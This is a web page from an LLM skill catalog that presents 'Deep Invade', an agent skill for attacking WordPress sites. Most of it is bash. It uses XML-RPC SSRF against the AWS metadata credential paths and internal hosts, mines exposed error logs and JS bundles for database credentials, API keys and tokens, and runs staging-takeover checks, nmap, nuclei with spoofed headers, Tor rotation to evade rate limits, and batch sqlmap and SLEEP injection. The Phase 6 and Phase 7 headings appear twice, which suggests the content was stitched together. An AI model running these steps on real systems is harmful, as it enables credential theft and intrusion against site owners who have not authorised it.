@@ -1,0 +1,358 @@
+<!doctype html>
+<html lang="zh-CN" data-type="software">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=5, user-scalable=yes, viewport-fit=cover">
+<meta name="description" content="Deep pentest WP: SSRF, plugin CVE, JS mine, port scan chain.">
+<meta name="theme-color" content="#f8fafb">
+<meta name="page-type" content="software">
+<meta name="site-kind" content="software">
+<title>Deep Invade Skill · 大模型技能合集</title>
+<link rel="stylesheet" href="../../assets/styles.css?v=9c14ac647d46">
+<link rel="icon" href="../../assets/favicon.png" type="image/png">
+<script defer src="../../assets/app.js?v=c4c67a4ad2ea"></script>
+</head>
+<body data-page="">
+<a class="skip" href="#main">跳到主要内容</a>
+<header class="topbar"><div class="wrap header-inner">
+<a class="brand" href="../../"><span class="logo" aria-hidden="true"><i></i></span>大模型技能合集</a>
+<nav class="site-nav" aria-label="主导航"><a href="../../">本周精选</a><a href="../../catalog/">技能库</a><a href="../../guide/">使用方法</a></nav>
+</div></header>
+<main id="main"><p id="copy-status" class="sr-only" aria-live="polite"></p>
+<div class="wrap narrow content-page">
+<a class="back" href="../../catalog/?repo=uphiago%2Frecon-skills">浏览同仓库技能</a>
+<section class="detail-head">
+<h1>Deep Invade Skill</h1>
+<p class="lede">Deep pentest WP: SSRF, plugin CVE, JS mine, port scan chain.</p>
+
+<div class="detail-actions"><button class="button button-primary" type="button" data-copy-skill-url="https://jiarus.github.io/llm-skill-room/skills/github-deep-invade-b0742ce8ca/" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制给 AI</button><a class="button button-outline" download href="../../downloads/github-deep-invade-b0742ce8ca-fd7e2e8105e8.zip">下载技能包</a><button class="copy-link" type="button" data-copy-skill-url="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/recon/deep-invade/SKILL.md" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制 GitHub 原文指令</button></div>
+
+</section>
+<section class="panel detail-trend"><div class="pick-chart star-chart-detail" data-star-history="uphiago/recon-skills" data-star-count="1414" data-chart-mode="detail">
+<header class="star-chart-head"><div><h2>星标增长趋势</h2><p data-period-growth>近 30 周累计新增 Star</p></div><p class="star-chart-current"><span>当前 Star</span><strong data-current-stars>1,414</strong></p></header><svg viewBox="0 0 760 300" role="img" aria-label="uphiago/recon-skills GitHub 星标增长曲线">
+<defs><linearGradient id="star-area-f171b433" x1="0" y1="0" x2="0" y2="1"><stop offset="0%" stop-color="#4d9285" stop-opacity=".22"/><stop offset="100%" stop-color="#4d9285" stop-opacity="0"/></linearGradient></defs>
+<path class="pick-chart-track" d="M78 238H742"/>
+</svg></div></section>
+<section class="panel skill-docs" aria-labelledby="skill-docs-title">
+<header><div><p class="eyebrow">原作者说明</p><h2 id="skill-docs-title">技能详细说明</h2></div><a href="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/recon/deep-invade/SKILL.md" target="_blank" rel="noopener">查看作者原文 ↗</a></header>
+<div class="skill-doc-body"><p>Focused follow-up methodology for WordPress targets prioritized by <code>wp-mass-recon</code>. It connects XML-RPC SSRF validation, exposed-log analysis, plugin version review, JavaScript inspection, staging discovery, service mapping, and API enumeration.</p><h4>When to Use</h4><ul><li><code>wp-mass-recon</code> scored a target &gt;= 6 (CORS confirmed, XMLRPC open, source leaks found).</li><li>You are assigned a single high-value target for deep assessment.</li><li>After surface recon, you need to find the chain that leads to RCE or data breach.</li><li>Multiple independent signals justify a deeper, target-specific follow-up.</li></ul><h4>Prerequisites</h4><ul><li><code>curl</code>, <code>python3</code>, and the tools required by each selected phase.</li><li>Target already scored &gt;= 6 from wp-mass-recon (WordPress confirmed, at least 2 of: CORS/XMLRPC/source leak).</li><li>Collaborator endpoint (Burp Collaborator, interactsh, or your own server) for SSRF/blind confirmation.</li><li><code>nmap</code> available when port scanning is in scope.</li></ul><h4>How to Run</h4><p>Execute probes in order. Each phase builds on the previous:</p><ol><li>Extended SSRF probe (XMLRPC pingback to IMDS, localhost, internal IPs)</li><li>Error log mining (fetch and grep for creds, paths, SQL)</li><li>Plugin CVE matrix (30+ REST namespaces, readme.txt versions)</li><li>JavaScript bundle analysis (11 regex patterns for secrets)</li><li>Subdomain/staging enumeration (crt.sh, httpx, WP install pages)</li><li>Port scan (nmap -F for MySQL, FTP, SSH, internal APIs)</li><li>API discovery (Swagger, GraphQL, WooCommerce, Gravity Forms)</li></ol><h4>Quick Reference</h4><div class="markdown-table-wrap"><table><thead><tr><th scope="col" style="text-align:left">Phase</th><th scope="col" style="text-align:left">Technique</th><th scope="col" style="text-align:left">Tool</th><th scope="col" style="text-align:left">Typical time</th></tr></thead><tbody><tr><td style="text-align:left">1</td><td style="text-align:left">XML-RPC SSRF validation with an authorized callback</td><td style="text-align:left">curl + callback service</td><td style="text-align:left">2 min</td></tr><tr><td style="text-align:left">2</td><td style="text-align:left">Exposed error-log analysis</td><td style="text-align:left">Python regex</td><td style="text-align:left">1 min</td></tr><tr><td style="text-align:left">3</td><td style="text-align:left">Plugin namespace and version review</td><td style="text-align:left">curl + regex</td><td style="text-align:left">3 min</td></tr><tr><td style="text-align:left">4</td><td style="text-align:left">JavaScript bundle analysis</td><td style="text-align:left"><code>js-secrets-extraction</code></td><td style="text-align:left">2 min</td></tr><tr><td style="text-align:left">5</td><td style="text-align:left">Subdomain and staging comparison</td><td style="text-align:left">crt.sh, httpx, curl</td><td style="text-align:left">5 min</td></tr><tr><td style="text-align:left">6</td><td style="text-align:left">Scoped port and service discovery</td><td style="text-align:left">nmap</td><td style="text-align:left">scope dependent</td></tr><tr><td style="text-align:left">7</td><td style="text-align:left">API description and route discovery</td><td style="text-align:left">curl + regex</td><td style="text-align:left">2 min</td></tr></tbody></table></div><h4>Procedure</h4><h5>Phase 1 — Extended SSRF Probe</h5><pre><code class="language-bash">TARGET=&quot;$1&quot;
+COLLAB=&quot;$2&quot;  # Your Burp Collaborator / interactsh URL
+
+echo &quot;[*] Phase 1: SSRF Probe&quot;
+
+# Test 1: Confirm pingback SSRF to your callback
+curl --max-time 30 --connect-timeout 10 -sk -X POST &quot;https://$TARGET/xmlrpc.php&quot; -H &quot;Content-Type: text/xml&quot; \
+  -d &quot;&lt;?xml version=\&quot;1.0\&quot;?&gt;&lt;methodCall&gt;&lt;methodName&gt;pingback.ping&lt;/methodName&gt;
+&lt;params&gt;&lt;param&gt;&lt;value&gt;&lt;string&gt;$COLLAB&lt;/string&gt;&lt;/value&gt;&lt;/param&gt;
+&lt;param&gt;&lt;value&gt;&lt;string&gt;https://$TARGET/?p=1&lt;/string&gt;&lt;/value&gt;&lt;/param&gt;&lt;/params&gt;&lt;/methodCall&gt;&quot; | grep faultCode
+
+echo &quot;[*] Check Collaborator for callback — if received, SSRF confirmed&quot;
+
+# Test 2: AWS IMDSv1 (15 paths)
+for path in &quot;&quot; &quot;iam/security-credentials/&quot; &quot;iam/security-credentials/admin&quot; \
+  &quot;iam/security-credentials/ec2-admin&quot; &quot;iam/security-credentials/s3-full-access&quot; \
+  &quot;user-data/&quot; &quot;placement/availability-zone&quot; &quot;public-keys/0/openssh-key&quot; \
+  &quot;network/interfaces/macs/&quot; &quot;security-groups&quot; &quot;ami-id&quot; &quot;hostname&quot; \
+  &quot;instance-id&quot; &quot;mac&quot; &quot;profile&quot;; do
+
+  result=$(curl --max-time 30 --connect-timeout 10 -sk -X POST &quot;https://$TARGET/xmlrpc.php&quot; -H &quot;Content-Type: text/xml&quot; \
+    -d &quot;&lt;?xml version=\&quot;1.0\&quot;?&gt;&lt;methodCall&gt;&lt;methodName&gt;pingback.ping&lt;/methodName&gt;
+&lt;params&gt;&lt;param&gt;&lt;value&gt;&lt;string&gt;http://169.254.169.254/latest/meta-data/$path&lt;/string&gt;&lt;/value&gt;&lt;/param&gt;
+&lt;param&gt;&lt;value&gt;&lt;string&gt;https://$TARGET/?p=1&lt;/string&gt;&lt;/value&gt;&lt;/param&gt;&lt;/params&gt;&lt;/methodCall&gt;&quot; 2&gt;/dev/null | grep -o &#x27;faultCode&gt;[0-9]*&#x27;)
+
+  code=$(echo &quot;$result&quot; | grep -o &#x27;[0-9]\+&#x27;)
+  [[ &quot;$code&quot; == &quot;0&quot; ]] &amp;&amp; echo &quot;[SSRF] IMDS reachable: /$path&quot; || echo &quot;[--]   IMDS blocked: /$path (faultCode=$code)&quot;
+  sleep 0.5
+done
+
+# Test 3: Internal network probes
+for ip in &quot;127.0.0.1:80&quot; &quot;127.0.0.1:3306&quot; &quot;127.0.0.1:8080&quot; &quot;127.0.0.1:3000&quot; \
+  &quot;10.0.0.1:80&quot; &quot;172.16.0.1:80&quot; &quot;192.168.0.1:80&quot; &quot;localhost:22&quot;; do
+
+  result=$(curl --max-time 30 --connect-timeout 10 -sk -X POST &quot;https://$TARGET/xmlrpc.php&quot; -H &quot;Content-Type: text/xml&quot; \
+    -d &quot;&lt;?xml version=\&quot;1.0\&quot;?&gt;&lt;methodCall&gt;&lt;methodName&gt;pingback.ping&lt;/methodName&gt;
+&lt;params&gt;&lt;param&gt;&lt;value&gt;&lt;string&gt;http://$ip/&lt;/string&gt;&lt;/value&gt;&lt;/param&gt;
+&lt;param&gt;&lt;value&gt;&lt;string&gt;https://$TARGET/?p=1&lt;/string&gt;&lt;/value&gt;&lt;/param&gt;&lt;/params&gt;&lt;/methodCall&gt;&quot; 2&gt;/dev/null | grep -o &#x27;faultCode&gt;[0-9]*&#x27;)
+
+  code=$(echo &quot;$result&quot; | grep -o &#x27;[0-9]\+&#x27;)
+  [[ &quot;$code&quot; == &quot;0&quot; ]] &amp;&amp; echo &quot;[SSRF] Internal reachable: $ip&quot; || true
+  sleep 0.5
+done</code></pre><h5>Phase 2 — Error Log Mining</h5><pre><code class="language-bash">TARGET=&quot;$1&quot;
+
+echo &quot;[*] Phase 2: Error Log Mining&quot;
+
+# Fetch error_log (can be multi-MB)
+curl -sk --max-time 30 --connect-timeout 10 &quot;https://$TARGET/error_log&quot; -o /tmp/error_log_$TARGET.txt 2&gt;/dev/null
+curl -sk --max-time 30 --connect-timeout 10 &quot;https://$TARGET/wp-content/debug.log&quot; &gt;&gt; /tmp/error_log_$TARGET.txt 2&gt;/dev/null
+
+size=$(wc -c &lt; /tmp/error_log_$TARGET.txt 2&gt;/dev/null)
+
+if [[ &quot;$size&quot; -gt 100 ]]; then
+  echo &quot;[+] Error log found: ${size} bytes&quot;
+
+  # Extract server paths
+  echo &quot;[*] Server paths:&quot;
+  grep -Eo &#x27;/[a-zA-Z0-9/_.-]+\.php&#x27; /tmp/error_log_$TARGET.txt 2&gt;/dev/null | sort -u | head -20
+
+  # Extract email addresses
+  echo &quot;[*] Email addresses:&quot;
+  grep -Eo &#x27;[a-zA-Z0-9._%+-]+@[a-zA-Z0-9.-]+\.[a-zA-Z]{2,}&#x27; /tmp/error_log_$TARGET.txt 2&gt;/dev/null | sort -u | head -10
+
+  # Extract DB credentials
+  echo &quot;[*] DB credentials:&quot;
+  grep -iE &#x27;mysql_connect|mysqli_connect|new PDO|DB_HOST|DB_USER|DB_PASSWORD|database.*password&#x27; /tmp/error_log_$TARGET.txt 2&gt;/dev/null | head -5
+
+  # Extract SQL queries
+  echo &quot;[*] SQL queries:&quot;
+  grep -iE &#x27;SELECT|INSERT|UPDATE|DELETE|FROM|WHERE|JOIN&#x27; /tmp/error_log_$TARGET.txt 2&gt;/dev/null | head -10
+
+  # Extract API keys
+  echo &quot;[*] API keys:&quot;
+  grep -iE &#x27;api_key|api_secret|access_token|auth_token|bearer&#x27; /tmp/error_log_$TARGET.txt 2&gt;/dev/null | head -5
+
+  # PHP error summary
+  echo &quot;[*] Error summary:&quot;
+  echo &quot;  Fatal: $(grep -ci &#x27;Fatal error&#x27; /tmp/error_log_$TARGET.txt)&quot;
+  echo &quot;  Warning: $(grep -ci &#x27;Warning&#x27; /tmp/error_log_$TARGET.txt)&quot;
+  echo &quot;  Notice: $(grep -ci &#x27;Notice&#x27; /tmp/error_log_$TARGET.txt)&quot;
+  echo &quot;  Deprecated: $(grep -ci &#x27;Deprecated&#x27; /tmp/error_log_$TARGET.txt)&quot;
+
+  # Date range
+  echo &quot;[*] Date range:&quot;
+  head -1 /tmp/error_log_$TARGET.txt | grep -Po &#x27;\[\d{2}-[A-Za-z]{3}-\d{4}&#x27; 2&gt;/dev/null
+  tail -1 /tmp/error_log_$TARGET.txt | grep -Po &#x27;\[\d{2}-[A-Za-z]{3}-\d{4}&#x27; 2&gt;/dev/null
+else
+  echo &quot;[-] No error log found&quot;
+fi</code></pre><h5>Phase 3 — Plugin CVE Matrix</h5><pre><code class="language-bash">TARGET=&quot;$1&quot;
+
+echo &quot;[*] Phase 3: Plugin CVE Matrix&quot;
+
+# Probe 30+ plugin REST namespaces
+declare -A PLUGINS
+PLUGINS[revslider]=&quot;/wp-json/revslider/v1/slides|CVE-2024-2534 (RCE)|Slider Revolution&quot;
+PLUGINS[elementskit]=&quot;/wp-json/elementskit/v1/|CVE-2023-6851/6853 (RCE)|ElementsKit&quot;
+PLUGINS[elementor]=&quot;/wp-json/elementor/v1/globals|CVE-2024-xxxx (info disclosure)|Elementor&quot;
+PLUGINS[gravityforms]=&quot;/wp-json/gf/v2/forms|CVE-2024-6115 (auth bypass)|Gravity Forms&quot;
+PLUGINS[jetpack]=&quot;/wp-json/jetpack/v4/|CVE-2024-1782 (info disclosure)|Jetpack&quot;
+PLUGINS[litespeed]=&quot;/wp-json/litespeed/v1/|CVE-2024-50550 (privilege escalation)|LiteSpeed Cache&quot;
+PLUGINS[woocommerce]=&quot;/wp-json/wc/v3/products|API info disclosure|WooCommerce&quot;
+PLUGINS[yoast]=&quot;/wp-json/yoast/v1/|SEO data disclosure|Yoast SEO&quot;
+PLUGINS[acf]=&quot;/wp-json/acf/v3/|CVE-2023-xxxx (info disclosure)|Advanced Custom Fields&quot;
+PLUGINS[contactform7]=&quot;/wp-json/contact-form-7/v1/|Configuration leak|Contact Form 7&quot;
+PLUGINS[solidwp]=&quot;/wp-json/solidwp-mail/v1/|Mail log disclosure|SolidWP Mail&quot;
+PLUGINS[wpsl]=&quot;/wp-json/wpsl/v1/|Store locator data|WP Store Locator&quot;
+PLUGINS[redirection]=&quot;/wp-json/redirection/v1/|Redirect log exposure|Redirection&quot;
+PLUGINS[wpml]=&quot;/wp-json/wpml/v1/|Translation data|WPML&quot;
+PLUGINS[rankmath]=&quot;/wp-json/rankmath/v1/|SEO data|Rank Math&quot;
+
+for plugin in &quot;${!PLUGINS[@]}&quot;; do
+  IFS=&#x27;|&#x27; read -r path cve name &lt;&lt;&lt; &quot;${PLUGINS[$plugin]}&quot;
+  code=$(curl -sk -o /dev/null -w &quot;%{http_code}&quot; --max-time 5 --connect-timeout 5 &quot;https://$TARGET$path&quot; 2&gt;/dev/null)
+  if [[ &quot;$code&quot; == &quot;200&quot; || &quot;$code&quot; == &quot;401&quot; || &quot;$code&quot; == &quot;403&quot; ]]; then
+    echo &quot;[PLUGIN] $name ($plugin) — HTTP $code — $cve&quot;
+
+    # If 200, try to get version from readme.txt
+    if [[ &quot;$code&quot; == &quot;200&quot; ]]; then
+      ver=$(curl -sk --max-time 5 --connect-timeout 5 &quot;https://$TARGET/wp-content/plugins/$plugin/readme.txt&quot; 2&gt;/dev/null | grep -i &quot;stable tag&quot; | head -1)
+      [[ -n &quot;$ver&quot; ]] &amp;&amp; echo &quot;         Version: $ver&quot;
+    fi
+  fi
+  sleep 0.5
+done
+
+# Also probe readme.txt for elementor, revslider (common alternate paths)
+for slug in &quot;elementor&quot; &quot;revslider&quot; &quot;js_composer&quot; &quot;wp-rocket&quot; \
+  &quot;wordfence&quot; &quot;woocommerce&quot; &quot;jetpack&quot; &quot;litespeed-cache&quot;; do
+  ver=$(curl -sk --max-time 5 --connect-timeout 5 &quot;https://$TARGET/wp-content/plugins/$slug/readme.txt&quot; 2&gt;/dev/null | grep -i &quot;stable tag&quot; | head -1)
+  [[ -n &quot;$ver&quot; ]] &amp;&amp; echo &quot;[VERSION] $slug: $ver&quot;
+  sleep 0.3
+done</code></pre><h5>Phase 4 — JavaScript Secret Extraction</h5><p>See <code>skill_view(name=&#x27;js-secrets-extraction&#x27;)</code> for full procedure. Quick scan:</p><pre><code class="language-bash">TARGET=&quot;$1&quot;
+
+# Fetch homepage and common JS bundles
+curl -sk --max-time 10 --connect-timeout 10 &quot;https://$TARGET/&quot; -o /tmp/page_$TARGET.html 2&gt;/dev/null
+JS_URLS=$(grep -Eo &#x27;src=&quot;[^&quot;]+\.js[^&quot;]*&quot;&#x27; /tmp/page_$TARGET.html 2&gt;/dev/null | sed &#x27;s/src=&quot;//;s/&quot;//&#x27; | head -10)
+
+for js_url in $JS_URLS; do
+  # Make relative URLs absolute
+  [[ &quot;$js_url&quot; =~ ^// ]] &amp;&amp; js_url=&quot;https:$js_url&quot;
+  [[ &quot;$js_url&quot; =~ ^/ ]] &amp;&amp; js_url=&quot;https://$TARGET$js_url&quot;
+
+  content=$(curl -sk --max-time 10 --connect-timeout 10 &quot;$js_url&quot; 2&gt;/dev/null)
+
+  # 11 regex patterns
+  echo &quot;$content&quot; | grep -Po &#x27;(?:api_key|apiKey|API_KEY)[&quot;\s:=]+[&quot;&#x27;\&#x27;&#x27;][A-Za-z0-9_-]{20,}&#x27;
+  echo &quot;$content&quot; | grep -Po &#x27;https?://[a-zA-Z0-9.-]+\.(?:amazonaws|cloudfront)\.(?:com|net)[^&quot;&#x27;\&#x27;&#x27;\s]*&#x27;
+  echo &quot;$content&quot; | grep -Eo &#x27;eyJ[A-Za-z0-9_-]{20,}\.[A-Za-z0-9_-]{20,}\.[A-Za-z0-9_-]{20,}&#x27;
+  echo &quot;$content&quot; | grep -Eo &#x27;AKIA[0-9A-Z]{16}&#x27;
+  echo &quot;$content&quot; | grep -Eo &#x27;[a-z0-9-]+\.firebaseio\.com&#x27;
+  echo &quot;$content&quot; | grep -Eo &#x27;[a-z0-9-]+\.supabase\.co&#x27;
+  echo &quot;$content&quot; | grep -Eo &#x27;sk_live_[0-9a-zA-Z]{24,}&#x27;
+  echo &quot;$content&quot; | grep -Eo &#x27;ghp_[0-9a-zA-Z]{36}&#x27;
+  echo &quot;$content&quot; | grep -Eo &#x27;xox[bprs]-[0-9a-zA-Z-]+&#x27;
+  echo &quot;$content&quot; | grep -Po &#x27;(?:10\.|172\.(?:1[6-9]|2[0-9]|3[01])\.|192\.168\.)\d{1,3}\.\d{1,3}&#x27;
+  echo &quot;$content&quot; | grep -Eo &#x27;AIza[0-9A-Za-z_-]{35}&#x27;
+  sleep 0.3
+done | sort -u</code></pre><h5>Phase 5 — Subdomain/Staging Discovery</h5><p>See <code>skill_view(name=&#x27;staging-subdomain-hunt&#x27;)</code> for full procedure. Quick scan:</p><pre><code class="language-bash">TARGET=&quot;$1&quot;
+DOMAIN=$(echo &quot;$TARGET&quot; | sed &#x27;s|https\?://||&#x27;)
+
+echo &quot;[*] Phase 5: Subdomain/Staging Discovery&quot;
+
+# crt.sh certificate transparency
+curl --max-time 30 --connect-timeout 10 -sk &quot;https://crt.sh/?q=%25.$DOMAIN&amp;output=json&quot; 2&gt;/dev/null | \
+  jq -r &#x27;.[].name_value&#x27; 2&gt;/dev/null | sed &#x27;s/\*\.//g&#x27; | sort -u &gt; /tmp/subs_$DOMAIN.txt
+
+sub_count=$(wc -l &lt; /tmp/subs_$DOMAIN.txt)
+echo &quot;[+] crt.sh: $sub_count subdomains&quot;
+
+# Filter for interesting ones
+echo &quot;[*] Interesting subdomains:&quot;
+grep -iE &#x27;staging|stage|dev|test|uat|beta|old|new|admin|portal|api|app|dashboard&#x27; /tmp/subs_$DOMAIN.txt | head -20
+
+# Probe them for WordPress install pages (staging takeover vector)
+echo &quot;[*] Staging takeover check:&quot;
+for sub in $(grep -iE &#x27;staging|stage|dev&#x27; /tmp/subs_$DOMAIN.txt | head -5); do
+  for path in &quot;/wp-admin/install.php&quot; &quot;/wp-admin/upgrade.php&quot; &quot;/wp-admin/setup-config.php&quot;; do
+    code=$(curl -sk -o /dev/null -w &quot;%{http_code}&quot; --max-time 5 --connect-timeout 5 &quot;https://$sub$path&quot; 2&gt;/dev/null)
+    [[ &quot;$code&quot; == &quot;200&quot; ]] &amp;&amp; echo &quot;[TAKEOVER] https://$sub$path — HTTP $code&quot;
+  done
+  sleep 0.5
+done</code></pre><h5>Phase 6 — Port Scan</h5><pre><code class="language-bash">TARGET=&quot;$1&quot;
+DOMAIN=$(echo &quot;$TARGET&quot; | sed &#x27;s|https\?://||&#x27;)
+
+echo &quot;[*] Phase 6: Port Scan&quot;
+
+nmap -F --open -T4 &quot;$DOMAIN&quot; -oN /tmp/nmap_$DOMAIN.txt 2&gt;/dev/null
+
+echo &quot;[*] Open ports:&quot;
+grep &#x27;open&#x27; /tmp/nmap_$DOMAIN.txt
+
+# Flag critical exposures
+grep -q &#x27;3306.*open&#x27; /tmp/nmap_$DOMAIN.txt &amp;&amp; echo &quot;[CRITICAL] MySQL 3306 open to internet!&quot;
+grep -q &#x27;27017.*open&#x27; /tmp/nmap_$DOMAIN.txt &amp;&amp; echo &quot;[CRITICAL] MongoDB 27017 open to internet!&quot;
+grep -q &#x27;6379.*open&#x27; /tmp/nmap_$DOMAIN.txt &amp;&amp; echo &quot;[HIGH] Redis 6379 open to internet!&quot;
+grep -q &#x27;8080.*open\|8081.*open\|8082.*open\|8084.*open&#x27; /tmp/nmap_$DOMAIN.txt &amp;&amp; echo &quot;[HIGH] Internal API port(s) exposed!&quot;
+grep -q &#x27;22.*open&#x27; /tmp/nmap_$DOMAIN.txt &amp;&amp; echo &quot;[INFO] SSH 22 open&quot;
+grep -q &#x27;21.*open&#x27; /tmp/nmap_$DOMAIN.txt &amp;&amp; echo &quot;[INFO] FTP 21 open&quot;</code></pre><h5>Phase 7 — API Discovery</h5><pre><code class="language-bash">TARGET=&quot;$1&quot;
+
+echo &quot;[*] Phase 7: API Discovery&quot;
+
+# Swagger / OpenAPI
+for path in &quot;swagger.json&quot; &quot;swagger.yaml&quot; &quot;openapi.json&quot; &quot;api-docs&quot; &quot;api/docs&quot; \
+  &quot;swagger-ui.html&quot; &quot;swagger/index.html&quot; &quot;api/v1/swagger.json&quot; &quot;v2/api-docs&quot; &quot;v3/api-docs&quot;; do
+  code=$(curl -sk -o /dev/null -w &quot;%{http_code}&quot; --max-time 5 --connect-timeout 5 &quot;https://$TARGET/$path&quot;)
+  [[ &quot;$code&quot; == &quot;200&quot; ]] &amp;&amp; echo &quot;[API] Swagger: /$path&quot;
+  sleep 0.3
+done
+
+# GraphQL
+for path in &quot;graphql&quot; &quot;api/graphql&quot; &quot;gql&quot; &quot;query&quot; &quot;wp/graphql&quot;; do
+  code=$(curl -sk -o /dev/null -w &quot;%{http_code}&quot; --max-time 5 --connect-timeout 5 &quot;https://$TARGET/$path&quot; \
+    -X POST -H &quot;Content-Type: application/json&quot; -d &#x27;{&quot;query&quot;:&quot;{__schema{types{name}}}&quot;}&#x27;)
+  [[ &quot;$code&quot; == &quot;200&quot; ]] &amp;&amp; echo &quot;[API] GraphQL: /$path&quot;
+  sleep 0.3
+done
+
+# WooCommerce API
+curl --max-time 30 --connect-timeout 10 -sk &quot;https://$TARGET/wp-json/wc/v3/&quot; | python3 -c &quot;
+import sys, json
+try:
+  data = json.load(sys.stdin)
+  if &#x27;namespace&#x27; in data:
+    print(&#x27;[API] WooCommerce REST API active&#x27;)
+except: pass&quot; 2&gt;/dev/null
+
+# Gravity Forms API
+curl --max-time 30 --connect-timeout 10 -sk &quot;https://$TARGET/wp-json/gf/v2/forms&quot; | python3 -c &quot;
+import sys, json
+try:
+  data = json.load(sys.stdin)
+  if isinstance(data, list) and len(data) &gt; 0:
+    print(f&#x27;[API] Gravity Forms: {len(data)} forms&#x27;)
+except: pass&quot; 2&gt;/dev/null</code></pre><h4>Pitfalls</h4><ul><li><strong>SSRF faultCode 0 is NOT proof of reachability.</strong> Some servers return 0 for unreachable hosts. Always confirm with your own collaborator callback first.</li><li><strong>Error logs can be multi-GB.</strong> Use <code>curl -r 0-100000</code> to fetch only the first 100KB for sampling.</li><li><strong>Plugin namespace HTTP 200 doesn&#x27;t mean the plugin is present.</strong> Some themes/setups return 200 for all <code>/wp-json/</code> paths. Check response body for actual plugin data.</li><li><strong>nmap requires root for SYN scan.</strong> Use <code>-sT</code> (TCP connect) if running as non-root inside the container.</li></ul><h4>Verification</h4><ul><li>Every SSRF callback MUST appear on your controlled collaborator/interactsh server.</li><li>Error log MUST contain real PHP errors (not be a generic HTML page).</li><li>Plugin CVEs MUST be verified against actual version numbers from readme.txt (not just namespace presence).</li><li>Port scan results MUST be confirmed with banner grab (<code>nmap -sV</code>).</li></ul><h5>Phase 6 — Nuclei Vulnerability Scanning</h5><p>Automated CVE and misconfiguration detection across all discovered hosts:</p><pre><code class="language-bash"># Scan all alive subdomains for known CVEs
+nuclei -l alive_subs.txt \
+  -t nuclei-templates/http/ \
+  -severity critical,high,medium \
+  -H &quot;X-Forwarded-For: 127.0.0.1&quot; \
+  -mhe 4 -rl 30 -es info \
+  -o nuclei_results.txt
+
+# Target exposure templates specifically
+nuclei -l alive_subs.txt \
+  -t nuclei-templates/http/exposures/ \
+  -o nuclei_exposures.txt
+
+# Network-level scans on discovered IPs
+nuclei -l unique_ips.txt \
+  -t nuclei-templates/network/ \
+  -H &quot;X-Forwarded-For: 127.0.0.1&quot; \
+  -mhe 4 -rl 30 -es info
+
+# Scan specific vulnerability classes
+for template in cves exposures misconfiguration technologies takeovers; do
+  nuclei -l alive_subs.txt \
+    -t nuclei-templates/http/$template/ \
+    -severity critical,high \
+    -o nuclei_${template}.txt
+done</code></pre><h5>Phase 7 — Tor Proxy Rotation</h5><p>Route all scanning through Tor to defeat IP-based rate limiting on aggressive targets:</p><pre><code class="language-bash"># Start Tor service
+sudo systemctl start tor
+
+# Test Tor connectivity
+curl --max-time 30 --connect-timeout 10 --socks5 127.0.0.1:9050 https://check.torproject.org/
+
+# nuclei through Tor — rotates IP every request
+nuclei -u https://target.com \
+  -p socks5://127.0.0.1:9050 \
+  -t nuclei-templates/http/
+
+# httpx through Tor
+cat alive_subs.txt | httpx -silent -proxy socks5://127.0.0.1:9050
+
+# curl through Tor
+curl --max-time 30 --connect-timeout 10 --socks5-hostname 127.0.0.1:9050 https://target.com
+
+# Use proxychains for any command
+proxychains4 nmap -sT -Pn target.com
+proxychains4 ffuf -u https://target.com/FUZZ -w $WEB_WORDLIST</code></pre><h5>Phase 8 — SQL Injection Scanning</h5><p>Automated SQLi detection on parameterized URLs discovered during enumeration:</p><pre><code class="language-bash"># Extract parameterized URLs for SQLi testing
+cat all_urls.txt | grep &quot;=&quot; | sort -u &gt; parameterized_urls.txt
+
+# sqlmap on individual endpoints
+sqlmap -u &quot;https://target.com/page.php?id=1&quot; --dbs --banner --batch --random-agent
+
+# From saved Burp request file
+sqlmap -r request.txt --dbs --banner --batch
+
+# Batch scanning: test all parameterized URLs
+cat parameterized_urls.txt | while read url; do
+  sqlmap -u &quot;$url&quot; --batch --random-agent --level 1 --risk 1 \
+    --smart --answers=&quot;follow=N,skip=Y&quot; 2&gt;/dev/null \
+    | grep -q &quot;is vulnerable&quot; &amp;&amp; echo &quot;VULNERABLE: $url&quot;
+done
+
+# nuclei SQLi templates
+nuclei -l parameterized_urls.txt \
+  -t nuclei-templates/http/vulnerabilities/sql-injection/ \
+  -severity critical,high \
+  -o nuclei_sqli.txt
+
+# Time-based blind SQLi detection (non-intrusive)
+cat parameterized_urls.txt | while read url; do
+  curl -sk --max-time 5 --connect-timeout 5 &quot;$url&#x27; AND SLEEP(5)--&quot; \
+    -w &quot;%{time_total}s — $url&quot; -o /dev/null
+  echo
+done | awk &#x27;$1 &gt; 4.5 {print &quot;SLOW: &quot; $0}&#x27;</code></pre></div>
+</section>
+<details class="panel source-panel" id="skill-source">
+<summary>技能来源</summary>
+<dl class="metadata"><dt>来源仓库</dt><dd><a href="https://github.com/uphiago/recon-skills/tree/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/recon/deep-invade">uphiago/recon-skills</a></dd>
+<dt>技能名称</dt><dd><code>deep-invade</code></dd>
+<dt>源版本</dt><dd><code>fd7e2e8105e8</code></dd>
+<dt>许可</dt><dd>MIT</dd></dl>
+<details><summary>查看文件校验值</summary><code class="checksum">SHA-256 8b3fd22283bc432193d1942d3e4d03019d7bd59b6d4ca6e4ef41cdcaf1f54e60</code></details>
+</details></div></main>
+<footer class="footer"><div class="wrap footer-inner">
+<span>大模型技能合集</span>
+<div class="footer-links"><a href="../../trending/">热门榜</a><a href="https://github.com/jiarus/llm-skill-room">源码</a></div>
+</div></footer>
+
+
+</body></html>
